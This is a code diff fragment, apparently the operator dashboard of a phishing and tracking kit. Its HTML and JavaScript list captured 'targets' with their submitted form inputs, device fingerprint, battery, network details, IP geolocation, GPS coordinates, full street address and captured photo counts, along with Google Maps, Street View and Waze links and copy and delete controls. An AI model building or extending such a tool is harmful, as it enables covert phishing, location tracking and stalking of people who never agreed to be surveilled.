+                        </div>
+                        
+                        <!-- DEVICE INFO -->
+                        ${t.device ? `
+                        <div class="data-section">
+                            <div class="section-title">
+                                <i class="fas fa-laptop"></i> DEVICE INFO
+                            </div>
+                            <div class="data-grid">
+                                <div class="data-item">
+                                    <div class="label">OS</div>
+                                    <div class="value">${t.device.os || 'Unknown'} ${t.device.osVersion || ''} (${t.device.browserEngine || ''})</div>
+                                </div>
+                                <div class="data-item">
+                                    <div class="label">Browser</div>
+                                    <div class="value">${t.device.browser || 'Unknown'} ${t.device.browserVersion || ''}</div>
+                                </div>
+                                <div class="data-item">
+                                    <div class="label">Platform</div>
+                                    <div class="value">${t.device.platform || 'Unknown'}</div>
+                                </div>
+                                <div class="data-item">
+                                    <div class="label">Language</div>
+                                    <div class="value">${t.device.language || 'Unknown'}</div>
+                                </div>
+                                <div class="data-item">
+                                    <div class="label">Languages</div>
+                                    <div class="value">${t.device.languages || 'Unknown'}</div>
+                                </div>
+                                <div class="data-item">
+                                    <div class="label">Screen</div>
+                                    <div class="value">${t.device.screen || 'Unknown'} (${t.device.colorDepth || ''})</div>
+                                </div>
+                                <div class="data-item">
+                                    <div class="label">Pixel Ratio</div>
+                                    <div class="value">${t.device.pixelRatio || '1'}</div>
+                                </div>
+                                <div class="data-item">
+                                    <div class="label">CPU Cores</div>
+                                    <div class="value">${t.device.hardwareConcurrency || 'Unknown'}</div>
+                                </div>
+                                <div class="data-item">
+                                    <div class="label">RAM</div>
+                                    <div class="value">${t.device.deviceMemory || 'Unknown'}</div>
+                                </div>
+                                <div class="data-item">
+                                    <div class="label">Timezone</div>
+                                    <div class="value">${t.device.timezone || 'Unknown'}</div>
+                                </div>
+                                <div class="data-item">
+                                    <div class="label">Cookies</div>
+                                    <div class="value">${t.device.cookies || 'Unknown'}</div>
+                                </div>
+                                <div class="data-item">
+                                    <div class="label">Do Not Track</div>
+                                    <div class="value">${t.device.doNotTrack || 'Not specified'}</div>
+                                </div>
+                            </div>
+                        </div>
+                        ` : ''}
+                        
+                        <!-- BATTERY INFO -->
+                        ${t.battery ? `
+                        <div class="data-section">
+                            <div class="section-title">
+                                <i class="fas fa-battery-three-quarters"></i> BATTERY
+                            </div>
+                            <div class="data-grid">
+                                <div class="data-item">
+                                    <div class="label">Level</div>
+                                    <div class="value">${t.battery.level || 'Unknown'}</div>
+                                </div>
+                                <div class="data-item">
+                                    <div class="label">Charging</div>
+                                    <div class="value">${t.battery.charging || 'Unknown'}</div>
+                                </div>
+                                <div class="data-item">
+                                    <div class="label">Time Left</div>
+                                    <div class="value">${t.battery.timeLeft || 'Unknown'}</div>
+                                </div>
+                            </div>
+                        </div>
+                        ` : ''}
+                        
+                        <!-- NETWORK INFO -->
+                        ${t.network ? `
+                        <div class="data-section">
+                            <div class="section-title">
+                                <i class="fas fa-wifi"></i> NETWORK
+                            </div>
+                            <div class="data-grid">
+                                <div class="data-item">
+                                    <div class="label">Type</div>
+                                    <div class="value">${t.network.type || 'Unknown'}</div>
+                                </div>
+                                <div class="data-item">
+                                    <div class="label">Effective Type</div>
+                                    <div class="value">${t.network.effectiveType || 'Unknown'}</div>
+                                </div>
+                                <div class="data-item">
+                                    <div class="label">Speed</div>
+                                    <div class="value">${t.network.downlink || 'Unknown'}</div>
+                                </div>
+                                <div class="data-item">
+                                    <div class="label">RTT</div>
+                                    <div class="value">${t.network.rtt || 'Unknown'}</div>
+                                </div>
+                                <div class="data-item">
+                                    <div class="label">Save Data</div>
+                                    <div class="value">${t.network.saveData || 'Unknown'}</div>
+                                </div>
+                            </div>
+                        </div>
+                        ` : ''}
+                        
+                        <!-- IP INFO -->
+                        ${t.ip ? `
+                        <div class="data-section">
+                            <div class="section-title">
+                                <i class="fas fa-globe"></i> IP INFO
+                            </div>
+                            <div class="data-grid">
+                                <div class="data-item">
+                                    <div class="label">IP</div>
+                                    <div class="value">${t.ip.ip || 'Unknown'}</div>
+                                </div>
+                                <div class="data-item">
+                                    <div class="label">Country</div>
+                                    <div class="value">${t.ip.country || 'Unknown'} (${t.ip.countryCode || ''})</div>
+                                </div>
+                                <div class="data-item">
+                                    <div class="label">Region</div>
+                                    <div class="value">${t.ip.region || 'Unknown'}</div>
+                                </div>
+                                <div class="data-item">
+                                    <div class="label">City</div>
+                                    <div class="value">${t.ip.city || 'Unknown'}</div>
+                                </div>
+                                <div class="data-item">
+                                    <div class="label">Postal</div>
+                                    <div class="value">${t.ip.postal || 'Unknown'}</div>
+                                </div>
+                                <div class="data-item">
+                                    <div class="label">Coordinates</div>
+                                    <div class="value">${t.ip.latitude || ''}, ${t.ip.longitude || ''}</div>
+                                </div>
+                                <div class="data-item">
+                                    <div class="label">Timezone</div>
+                                    <div class="value">${t.ip.timezone || 'Unknown'}</div>
+                                </div>
+                                <div class="data-item">
+                                    <div class="label">ISP</div>
+                                    <div class="value">${t.ip.isp || 'Unknown'}</div>
+                                </div>
+                                <div class="data-item">
+                                    <div class="label">Organization</div>
+                                    <div class="value">${t.ip.org || 'Unknown'}</div>
+                                </div>
+                                <div class="data-item">
+                                    <div class="label">ASN</div>
+                                    <div class="value">${t.ip.asn || 'Unknown'}</div>
+                                </div>
+                            </div>
+                        </div>
+                        ` : ''}
+                        
+                        <!-- GPS LOCATION -->
+                        ${t.gps && t.gps.lat && t.gps.lat !== 'Denied' && t.gps.lat !== 'Not supported' ? `
+                        <div class="address-section">
+                            <div class="address-title">
+                                <i class="fas fa-map-marker-alt"></i> GPS LOCATION
+                            </div>
+                            
+                            <div class="data-grid">
+                                <div class="data-item">
+                                    <div class="label">Latitude</div>
+                                    <div class="value">${t.gps.lat}</div>
+                                </div>
+                                <div class="data-item">
+                                    <div class="label">Longitude</div>
+                                    <div class="value">${t.gps.lon}</div>
+                                </div>
+                                <div class="data-item">
+                                    <div class="label">Accuracy</div>
+                                    <div class="value">${t.gps.accuracy || 'N/A'}</div>
+                                </div>
+                                <div class="data-item">
+                                    <div class="label">Altitude</div>
+                                    <div class="value">${t.gps.altitude || 'N/A'}</div>
+                                </div>
+                                <div class="data-item">
+                                    <div class="label">Speed</div>
+                                    <div class="value">${t.gps.speed || 'N/A'}</div>
+                                </div>
+                            </div>
+                            
+                            ${t.gps.address ? `
+                            <div style="margin-top: 15px;">
+                                <div class="address-title" style="font-size:0.9rem;">
+                                    <i class="fas fa-home"></i> FULL ADDRESS
+                                </div>
+                                <div class="address-grid">
+                                    ${t.gps.address.road && t.gps.address.road !== '-' ? `
+                                    <div class="address-item">
+                                        <div class="label">Jalan</div>
+                                        <div class="value">${t.gps.address.road}</div>
+                                    </div>
+                                    ` : ''}
+                                    ${t.gps.address.village && t.gps.address.village !== '-' ? `
+                                    <div class="address-item">
+                                        <div class="label">Kelurahan</div>
+                                        <div class="value">${t.gps.address.village}</div>
+                                    </div>
+                                    ` : ''}
+                                    ${t.gps.address.suburb && t.gps.address.suburb !== '-' ? `
+                                    <div class="address-item">
+                                        <div class="label">Kecamatan</div>
+                                        <div class="value">${t.gps.address.suburb}</div>
+                                    </div>
+                                    ` : ''}
+                                    ${t.gps.address.city && t.gps.address.city !== '-' ? `
+                                    <div class="address-item">
+                                        <div class="label">Kota</div>
+                                        <div class="value">${t.gps.address.city}</div>
+                                    </div>
+                                    ` : ''}
+                                    ${t.gps.address.state && t.gps.address.state !== '-' ? `
+                                    <div class="address-item">
+                                        <div class="label">Provinsi</div>
+                                        <div class="value">${t.gps.address.state}</div>
+                                    </div>
+                                    ` : ''}
+                                    ${t.gps.address.country && t.gps.address.country !== '-' ? `
+                                    <div class="address-item">
+                                        <div class="label">Negara</div>
+                                        <div class="value">${t.gps.address.country}</div>
+                                    </div>
+                                    ` : ''}
+                                    ${t.gps.address.postcode && t.gps.address.postcode !== '-' ? `
+                                    <div class="address-item">
+                                        <div class="label">Kode Pos</div>
+                                        <div class="value">${t.gps.address.postcode}</div>
+                                    </div>
+                                    ` : ''}
+                                </div>
+                            </div>
+                            ` : ''}
+                            
+                            <!-- Navigation Links -->
+                            <div class="nav-links">
+                                ${t.gps.googleMaps ? `
+                                <a href="${t.gps.googleMaps}" target="_blank" class="nav-link">
+                                    <i class="fas fa-map"></i> Google Maps
+                                </a>
+                                ` : ''}
+                                ${t.gps.googleStreetView ? `
+                                <a href="${t.gps.googleStreetView}" target="_blank" class="nav-link">
+                                    <i class="fas fa-street-view"></i> Street View
+                                </a>
+                                ` : ''}
+                                ${t.gps.waze ? `
+                                <a href="${t.gps.waze}" target="_blank" class="nav-link">
+                                    <i class="fab fa-waze"></i> Waze
+                                </a>
+                                ` : ''}
+                            </div>
+                        </div>
+                        ` : ''}
+                        
+                        <!-- MEMORY INFO -->
+                        ${t.memory && t.memory.jsHeapSizeLimit !== 'Unknown' ? `
+                        <div class="data-section">
+                            <div class="section-title">
+                                <i class="fas fa-microchip"></i> MEMORY USAGE
+                            </div>
+                            <div class="data-grid">
+                                <div class="data-item">
+                                    <div class="label">Heap Limit</div>
+                                    <div class="value">${t.memory.jsHeapSizeLimit}</div>
+                                </div>
+                                <div class="data-item">
+                                    <div class="label">Total Heap</div>
+                                    <div class="value">${t.memory.totalJSHeapSize}</div>
+                                </div>
+                                <div class="data-item">
+                                    <div class="label">Used Heap</div>
+                                    <div class="value">${t.memory.usedJSHeapSize}</div>
+                                </div>
+                            </div>
+                        </div>
+                        ` : ''}
+                        
+                        <!-- STORAGE INFO -->
+                        ${t.storage ? `
+                        <div class="data-section">
+                            <div class="section-title">
+                                <i class="fas fa-database"></i> STORAGE
+                            </div>
+                            <div class="data-grid">
+                                <div class="data-item">
+                                    <div class="label">LocalStorage</div>
+                                    <div class="value">${t.storage.localStorage || 'Unknown'}</div>
+                                </div>
+                                <div class="data-item">
+                                    <div class="label">SessionStorage</div>
+                                    <div class="value">${t.storage.sessionStorage || 'Unknown'}</div>
+                                </div>
+                                <div class="data-item">
+                                    <div class="label">Cookies</div>
+                                    <div class="value">${t.storage.cookies || 'Unknown'}</div>
+                                </div>
+                            </div>
+                        </div>
+                        ` : ''}
+                        
+                        <!-- SENSOR INFO -->
+                        ${t.sensor ? `
+                        <div class="data-section">
+                            <div class="section-title">
+                                <i class="fas fa-mobile-alt"></i> SENSOR
+                            </div>
+                            <div class="data-grid">
+                                <div class="data-item">
+                                    <div class="label">Touch Screen</div>
+                                    <div class="value">${t.sensor.touchScreen || 'Unknown'}</div>
+                                </div>
+                                <div class="data-item">
+                                    <div class="label">Max Touch Points</div>
+                                    <div class="value">${t.sensor.maxTouchPoints || 'Unknown'}</div>
+                                </div>
+                                <div class="data-item">
+                                    <div class="label">Vibrate</div>
+                                    <div class="value">${t.sensor.vibrate || 'Unknown'}</div>
+                                </div>
+                                <div class="data-item">
+                                    <div class="label">Orientation</div>
+                                    <div class="value">${t.sensor.orientation || 'Unknown'}</div>
+                                </div>
+                            </div>
+                        </div>
+                        ` : ''}
+                        
+                        <!-- PHOTOS -->
+                        ${t.photos ? `
+                        <div class="photo-badge">
+                            <i class="fas fa-camera"></i> ${t.photos} photo(s) captured
+                        </div>
+                        ` : ''}
+                        
+                        <!-- ACTION BUTTONS -->
+                        <div class="target-actions">
+                            <button class="action-btn" onclick="copyTarget('${t.id}')">
+                                <i class="fas fa-copy"></i> Copy
+                            </button>
+                            <button class="action-btn" onclick="viewDetails('${t.id}')">
+                                <i class="fas fa-eye"></i> View JSON
+                            </button>
+                            <button class="action-btn" onclick="deleteTarget('${t.id}')" style="color: var(--danger);">
+                                <i class="fas fa-trash"></i> Delete
+                            </button>
+                        </div>
+                    </div>
+                `;
+            });
+            
+            document.getElementById('targetList').innerHTML = html;
+        }
+
+        // ===========================================
+        // STATS UPDATE
+        // ===========================================
+        function updateStats() {
+            document.getElementById('totalTargets').textContent = targets.length;
+            
+            let today = new Date().toDateString();
+            let todayCount = targets.filter(t => new Date(t.waktu).toDateString() === today).length;
+            document.getElementById('totalToday').textContent = todayCount;
+            
+            let photos = targets.reduce((a, t) => a + (t.photos || 0), 0);
+            document.getElementById('totalPhotos').textContent = photos;
+            
+            let gpsFixed = targets.filter(t => t.gps && t.gps.lat && t.gps.lat !== 'Denied').length;
+            document.getElementById('totalGPS').textContent = gpsFixed;
+            
+            let addressCount = targets.filter(t => t.gps && t.gps.address && t.gps.address.city !== '-').length;
+            document.getElementById('totalAddress').textContent = addressCount;
+            
+            let activeNow = targets.filter(t => (Date.now() - new Date(t.waktu)) / 60000 < 5).length;
+            document.getElementById('activeNow').textContent = activeNow;
+        }
+
+        // ===========================================
+        // TARGET ACTIONS
+        // ===========================================
+        function copyTarget(id) {
+            let target = targets.find(t => t.id === id);
+            let text = `Target: ${target.target}\nWaktu: ${target.waktu}\nInput: ${JSON.stringify(target.inputs)}`;
+            
+            if (target.gps && target.gps.lat && target.gps.lat !== 'Denied') {
+                text += `\nLokasi: ${target.gps.lat}, ${target.gps.lon}`;
+                text += `\nMaps: https://maps.google.com/?q=${target.gps.lat},${target.gps.lon}`;
+            }
+            
+            navigator.clipboard.writeText(text);
+            showRefresh('✅ Data copied');
+        }
+
+        function viewDetails(id) {
+            let target = targets.find(t => t.id === id);
+            alert(JSON.stringify(target, null, 2));
+        }
+
+        function deleteTarget(id) {
+            targets = targets.filter(t => t.id !== id);
+            localStorage.setItem('phis_targets', JSON.stringify(targets));
+            updateStats();
+            displayTargets();
+            showRefresh('🗑️ Target deleted');
+        }
+
+        function clearAll() {
+            if (confirm('Clear all targets?')) {
+                targets = [];
+                localStorage.setItem('phis_targets', '[]');
+                updateStats();
+                displayTargets();
+                showRefresh('🧹 All cleared');
+            }
+        }
+
+        function forceRefresh() {
+            updateStats();
+            displayTargets();
+            showRefresh('🔄 Refreshed');
+        }
+
+        function showRefresh(msg) {
+            let indicator = document.getElementById('refreshIndicator');
+            document.getElementById('refreshMsg').textContent = msg;
+            indicator.style.display = 'flex';
+            setTimeout(() => {
+                indicator.style.display = 'none';
+            }, 2000);
+        }
+
+        // ===========================================
+        // CHECK NEW DATA
+        // ===========================================
+        function checkNewData() {
+            try {
+                let newData = localStorage.getItem('phis_new_target');
+                if (newData) {
+                    let data = JSON.parse(newData);
+                    
+                    let exists = targets.some(t => t.id === data.id);
+                    if (!exists) {
+                        targets.unshift(data);
+                        if (targets.length > 100) targets.pop();
+                        localStorage.setItem('phis_targets', JSON.stringify(targets));
+                        
+                        updateStats();
+                        displayTargets();
+                        
+                        let location = data.gps && data.gps.address ? data.gps.address.city : 'Unknown';
+                        showRefresh(`📍 New: ${data.target} @ ${location}`);
+                    }
+                    
+                    localStorage.removeItem('phis_new_target');
+                }
+            } catch (e) {}
+        }
+
+        // ===========================================
+        // INIT
+        // ===========================================
+        updateMethodGrid();
+        updateLink();
+        updateStats();
+        displayTargets();
+        testBot();
+        
+        setInterval(checkNewData, 1000);
+        
+        document.getElementById('searchInput').addEventListener('input', displayTargets);
+        document.getElementById('filterMode').addEventListener('change', displayTargets);
+    </script>
+</body>
+</html>
